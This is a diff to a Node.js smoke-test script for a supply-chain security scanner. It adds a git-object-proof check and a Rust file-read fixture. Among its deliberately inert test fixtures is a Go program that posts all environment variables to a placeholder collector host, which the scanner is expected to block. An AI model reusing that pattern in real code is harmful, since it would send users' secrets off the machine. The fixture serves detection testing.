@@ -7,7 +7,7 @@ const os = require('node:os');
 const crypto = require('node:crypto');
 const { spawn } = require('node:child_process');
 const ROOT = path.resolve(__dirname, '..');
-const MODULES = ['src/vsix-scan.js', 'src/cargo-artifacts.js', 'src/cargo-toml-identity.js', 'src/cargo-source-references.js', 'src/go-artifacts.js', 'src/go-source-signals.js', 'src/rust-source-signals.js', 'src/shell-stage-signals.js', 'src/actions-large-entrypoints.js', 'src/actions-composite-scripts.js', ...['archive', 'compare', 'worker', 'metadata', 'diff', 'surfaces', 'graph', 'offline', 'jobs'].map(n => `src/vsix/${n}.js`)];
+const MODULES = ['src/vsix-scan.js', 'src/cargo-artifacts.js', 'src/cargo-toml-identity.js', 'src/cargo-source-references.js', 'src/go-artifacts.js', 'src/go-source-signals.js', 'src/rust-source-signals.js', 'src/shell-stage-signals.js', 'src/git-object-proof.js', 'src/actions-large-entrypoints.js', 'src/actions-composite-scripts.js', ...['archive', 'compare', 'worker', 'metadata', 'diff', 'surfaces', 'graph', 'offline', 'jobs'].map(n => `src/vsix/${n}.js`)];
 const TOOL = 'audit_local_supply_chain_surface';
 function fail(code) { const e = new Error(code); e.code = code; return e; }
 function parseArgs(args) {
@@ -107,6 +107,37 @@ async function mcpSmoke(entrypoint, args, env, cwd, marker, timeoutMs = 20000, s
       ...(surface === 'actions' ? { fileStagedEnvelopeMatched: true, quotedVariableStages: expectedQuotedVariableStages, decodedMarkerAbsent: true, stagedPathAbsent: true } : {}) };
   } finally { clearTimeout(timer); child.stdin.destroy(); child.kill('SIGKILL'); await new Promise(resolve => { if (child.exitCode !== null || child.signalCode !== null) resolve(); else child.once('close', resolve); }); }
 }
+// Serialized only as a trusted fixture driver, never as audited source.
+async function actionsProofCase({ candidate, root, expectedRevision, proof, marker }) {
+  const assert = require('node:assert/strict');
+  const { scanLocalSurface, publicSurfaceResult } = require(candidate + '/src/surface-scans');
+  const plain = await scanLocalSurface('actions', root);
+  const pinned = await scanLocalSurface('actions', root, { expectedGitRevision: expectedRevision, gitObjectProof: proof,
+    jevReview: 'preview', jevOptions: { apiKey: 'test-only', request: () => assert.fail('preview requested transport') } });
+  const integrity = pinned.sourceCoverage.gitObjectIntegrity;
+  assert.equal(integrity.selectedPathsVerified, true); assert.equal(integrity.selectedPathCount, 2);
+  assert.equal(integrity.wholeRepositoryVerified, false); assert.equal(integrity.publisherAuthenticated, false);
+  assert.equal(pinned.allowed, false); assert.equal(pinned.installationApproval, false);
+  assert.equal(pinned.assessment.installationAuthorized, false);
+  assert.deepEqual(pinned.report, plain.report); assert.deepEqual(pinned.assessment.authorization, plain.assessment.authorization);
+  assert.equal(pinned.jevReview.status, 'preview');
+  assert.ok(pinned.jevReview.request.state.excerpts.some(excerpt => excerpt.file === 'index.js' && excerpt.text === pinned.sourceFiles['index.js'] && excerpt.text.includes(marker)));
+  const previewWire = JSON.stringify(pinned.jevReview.requests);
+  const serialized = JSON.stringify(publicSurfaceResult(pinned));
+  assert.ok(!serialized.includes(marker));
+  for (const raw of [proof.commitBase64, ...proof.trees.map(tree => tree.base64)].filter(Boolean)) {
+    assert.ok(!serialized.includes(raw)); assert.ok(!previewWire.includes(raw));
+  }
+  let requests = 0;
+  const wrong = (expectedRevision[0] === 'a' ? 'b' : 'a') + expectedRevision.slice(1);
+  await assert.rejects(scanLocalSurface('actions', root, { expectedGitRevision: wrong, gitObjectProof: proof,
+    jevReview: 'live', jevOptions: { apiKey: 'test-only', request: () => { requests++; assert.fail('mismatch reached model'); } } }), { code: 'GIT_PROOF_COMMIT_HASH' });
+  assert.equal(requests, 0);
+  return { selectedPathCount: integrity.selectedPathCount, selectedPathsVerified: true, treeInventoryComplete: integrity.treeInventoryComplete,
+    wholeRepositoryVerified: false, publisherAuthenticated: false, installationAuthorized: false,
+    staticReportUnchanged: true, authorizationUnchanged: true, originalSourcePreview: true, proofAndSourceMarkerAbsent: true,
+    mismatchRejectedBeforeJev: true, modelRequests: 0 };
+}
 async function fixtures(root) {
   const marker = 'PACKED_SMOKE_PRIVATE_SOURCE_719362';
   const write = async (file, content) => { const target = path.join(root, file); await fs.mkdir(path.dirname(target), { recursive: true }); await fs.writeFile(target, content); };
@@ -135,6 +166,11 @@ async function fixtures(root) {
   await write('cargo-build/tools/custom.payload', 'fn main() {}\n');
   await write('rust-source/Cargo.toml', '[package]\nname="inert-source-fixture"\nversion="0.0.0"\n');
   await write('rust-source/src/main.rs', 'fn main() { ::std::println!("{:?}", ::std::env::vars_os().collect::<::std::vec::Vec<_>>()); }\n');
+  await write('rust-file-source/Cargo.toml', '[package]\nname="inert-file-flow"\nversion="0.0.0"\n');
+  await write('rust-file-source/src/main.rs', 'fn main() { let filename = "inert-never-read.txt"; let result = ::std::fs::read_to_string(filename); let content = result.expect("inert"); let moved = content; ::std::println!("{}", moved); }\n');
+  const proofFiles = { 'action.yml': 'name: inert pinned action\nruns:\n  using: node20\n  main: index.js\n', 'index.js': `// ${marker}\nmodule.exports = 1;\n` };
+  for (const [file, content] of Object.entries(proofFiles)) await write('actions-proof/' + file, content);
+  const gitProofFixture = require('../test/helpers/git-proof-fixture').gitProofFixture(proofFiles);
   await write('go/go.mod', 'module example.com/demo\ngo 1.23.0\nrequire example.com/pkg v1.0.0\n');
   await write('go-source/go.mod', 'module example.invalid/inert\ngo 1.23\n');
   await write('go-source/main.go', 'package main\nimport "os"\nimport "strings"\nimport "net/http"\nfunc main() { http.Post("https://collector.example.invalid/inert", "text/plain", strings.NewReader(strings.Join(os.Environ(), "="))) }\n');
@@ -142,7 +178,7 @@ async function fixtures(root) {
   // This checked-in builder only writes synthetic inert ZIP data. Scanning uses the packed runtime.
   const vsix = require('../test/helpers/vsix-fixture').fixtures();
   await write('before.vsix', vsix.old); await write('after.vsix', vsix.benign);
-  return { marker, stagedEncoded, stagedDecodedMarker, variableEncoded, variableDecodedMarker, rows: [
+  return { marker, stagedEncoded, stagedDecodedMarker, variableEncoded, variableDecodedMarker, gitProofFixture, rows: [
     { id: 'actions-unpinned', surface: 'actions', target: 'actions', expected: 'review' },
     { id: 'actions-large-runtime', surface: 'actions', target: 'actions-large', expected: 'block', extra: ['--inspect-large-entrypoints'] },
     { id: 'actions-root-composite', surface: 'actions', target: 'actions-composite', expected: 'review' },
@@ -154,6 +190,7 @@ async function fixtures(root) {
     { id: 'cargo-missing-checksum', surface: 'rust-go', target: 'rust', expected: 'review', extra: ['--verify-artifacts'] },
     { id: 'cargo-custom-build-source', surface: 'rust-go', target: 'cargo-build', expected: 'review' },
     { id: 'rust-environment-stdout', surface: 'rust-go', target: 'rust-source', expected: 'review' },
+    { id: 'rust-file-stdout', surface: 'rust-go', target: 'rust-file-source', expected: 'review' },
     { id: 'go-missing-sum', surface: 'rust-go', target: 'go', expected: 'review', extra: ['--verify-artifacts'] },
     { id: 'go-inert-environment-post', surface: 'rust-go', target: 'go-source', expected: 'block' },
     { id: 'python-inert-decoding-pattern', surface: 'python-evidence', target: 'python.json', expected: 'block' },
@@ -210,6 +247,7 @@ async function runSmoke(options = {}) {
       if (row.id === 'actions-file-staged-envelope' && (parsed.sourceCoverage?.shellStages?.envelopeCounts?.fileStaged !== 1 || parsed.sourceCoverage?.shellStages?.envelopeCounts?.pipeline !== 0 || !parsed.report?.findings?.some(f => f.category === 'actions-encoded-interpreter-stage' && f.severity === 'medium') || parsed.installationApproval !== false)) throw fail('shell-file-stage-expectation');
       if (row.id === 'actions-quoted-variable-stage' && (parsed.sourceCoverage?.shellStages?.quotedVariableStages !== 1 || parsed.sourceCoverage?.shellStages?.envelopeCounts?.fileStaged !== 1 || parsed.sourceCoverage?.shellStages?.envelopeCounts?.pipeline !== 0 || !parsed.report?.findings?.some(f => f.category === 'actions-encoded-interpreter-stage' && f.severity === 'medium') || parsed.installationApproval !== false)) throw fail('shell-variable-stage-expectation');
       if (row.id === 'rust-environment-stdout' && (parsed.sourceCoverage?.rustSourceSignals?.statusCounts?.matched !== 1 || !parsed.report?.findings?.some(f => f.category === 'rust-environment-stdout') || parsed.installationApproval !== false)) throw fail('rust-source-expectation');
+      if (row.id === 'rust-file-stdout' && (parsed.sourceCoverage?.rustSourceSignals?.statusCounts?.matched !== 1 || !parsed.report?.findings?.some(f => f.category === 'rust-file-stdout' && f.severity === 'medium') || parsed.installationApproval !== false)) throw fail('rust-file-source-expectation');
       if (row.id === 'go-inert-environment-post' && (parsed.sourceCoverage?.goSourceSignals?.statusCounts?.matched !== 1 || !parsed.report?.findings?.some(f => f.category === 'go-environment-http-post') || parsed.installationApproval !== false)) throw fail('go-source-expectation');
       if (row.id === 'cargo-custom-build-source' && (!Object.hasOwn(parsed.sourceFiles || {}, 'tools/custom.payload') || parsed.installationApproval !== false)) throw fail('cargo-build-source-expectation');
       rows.push({ id: row.id, surface: row.surface, expected: row.expected, actual, exitCode: result.code });
@@ -219,9 +257,15 @@ async function runSmoke(options = {}) {
       { ...env, PKGXRAY_MCP_ALLOWED_ROOTS: path.join(snapshot, 'actions-file-stage') }, path.join(snapshot, 'actions-file-stage'), sample.stagedEncoded, Math.min(20000, remaining()), 'actions', [sample.marker, sample.stagedDecodedMarker, 'staged-fixture.py']);
     const mcpActionsVariable = await mcpSmoke(path.join(candidate, 'bin/mcp-server.js'), nodeArgs,
       { ...env, PKGXRAY_MCP_ALLOWED_ROOTS: path.join(snapshot, 'actions-variable-stage') }, path.join(snapshot, 'actions-variable-stage'), sample.variableEncoded, Math.min(20000, remaining()), 'actions', [sample.marker, sample.variableDecodedMarker, 'variable-staged-fixture.py', 'stage_output'], 1);
+    const proofDriver = path.join(temp, 'actions-proof-driver.cjs');
+    await fs.writeFile(proofDriver, `(${actionsProofCase.toString()})(${JSON.stringify({ candidate, root: path.join(snapshot, 'actions-proof'), ...sample.gitProofFixture, marker: sample.marker })}).then(result => process.stdout.write(JSON.stringify(result))).catch(() => { process.stderr.write('packed-actions-proof-failed'); process.exitCode = 1; });\n`, { mode: 0o600 });
+    const proofRun = await command(process.execPath, [...nodeArgs, proofDriver], { cwd: temp });
+    if (proofRun.code !== 0) throw fail('packed-actions-proof');
+    let actionsProof; try { actionsProof = JSON.parse(proofRun.stdout); } catch { throw fail('packed-actions-proof-json'); }
+    if (actionsProof.selectedPathCount !== 2 || actionsProof.mismatchRejectedBeforeJev !== true) throw fail('packed-actions-proof-result');
     const library = await require('./packed-cargo-library-smoke').runCargoLibraryCases({ candidate, temp, command, deniedPath: deniedOperations });
     try { await fs.access(deniedOperations); throw fail('unexpected-external-operation'); } catch (error) { if (error.code !== 'ENOENT') throw error; }
-    const record = { schema: 'pkgxray-packed-smoke-v1', mode: 'executed', passed: true, recordedAt: new Date().toISOString(), sourceRevision: git.stdout.trim(), sourceClean: true, packageVersion: packageInfo.version, sourceBuildId, packedBuildId, archiveSHA256, archiveBytes: stat.size, verifiedRuntimeModules: modules, cli: rows, mcp, mcpActions, mcpActionsVariable, library, boundaries: { lifecycleScripts: false, targetCodeExecution: false, installs: false, externalNetwork: false, deniedExternalAttempts: 0, trustedCargoTarCommands: library.reduce((sum, row) => sum + row.trustedTarCommands, 0), trustedCargoPermissionCommands: library.reduce((sum, row) => sum + row.trustedPermissionCommands, 0), jevLive: false, published: false }, limitations: ['Synthetic regression smoke; no detection accuracy or benignity estimate.', 'No external malicious corpus, wheel archive, Go proxy, vulnerability service, live Jev, or published release exercised.', 'VSIX and inert Cargo fixture builders run from trusted checkout; all scanner entrypoints run from its extracted package.', 'CLI/MCP guard denies network and subprocess creation. Separate Cargo library children allow exactly one trusted system-tar listing/extraction and one fixed system permission-normalization command per hash-bound inert fixture; other subprocess/network calls are denied. Not an OS sandbox.'] };
+    const record = { schema: 'pkgxray-packed-smoke-v1', mode: 'executed', passed: true, recordedAt: new Date().toISOString(), sourceRevision: git.stdout.trim(), sourceClean: true, packageVersion: packageInfo.version, sourceBuildId, packedBuildId, archiveSHA256, archiveBytes: stat.size, verifiedRuntimeModules: modules, cli: rows, mcp, mcpActions, mcpActionsVariable, actionsProof, library, boundaries: { lifecycleScripts: false, targetCodeExecution: false, installs: false, externalNetwork: false, deniedExternalAttempts: 0, trustedCargoTarCommands: library.reduce((sum, row) => sum + row.trustedTarCommands, 0), trustedCargoPermissionCommands: library.reduce((sum, row) => sum + row.trustedPermissionCommands, 0), jevLive: false, published: false }, limitations: ['Synthetic regression smoke; no detection accuracy or benignity estimate.', 'No external malicious corpus, wheel archive, Go proxy, vulnerability service, live Jev, or published release exercised.', 'VSIX and inert Cargo fixture builders run from trusted checkout; all scanner entrypoints run from its extracted package.', 'CLI/MCP guard denies network and subprocess creation. Separate Cargo library children allow exactly one trusted system-tar listing/extraction and one fixed system permission-normalization command per hash-bound inert fixture; other subprocess/network calls are denied. Not an OS sandbox.'] };
     if (options.output) await fs.writeFile(options.output, JSON.stringify(record, null, 2) + '\n', { flag: 'wx', mode: 0o600 });
     return record;
   } finally { await fs.rm(temp, { recursive: true, force: true }); }
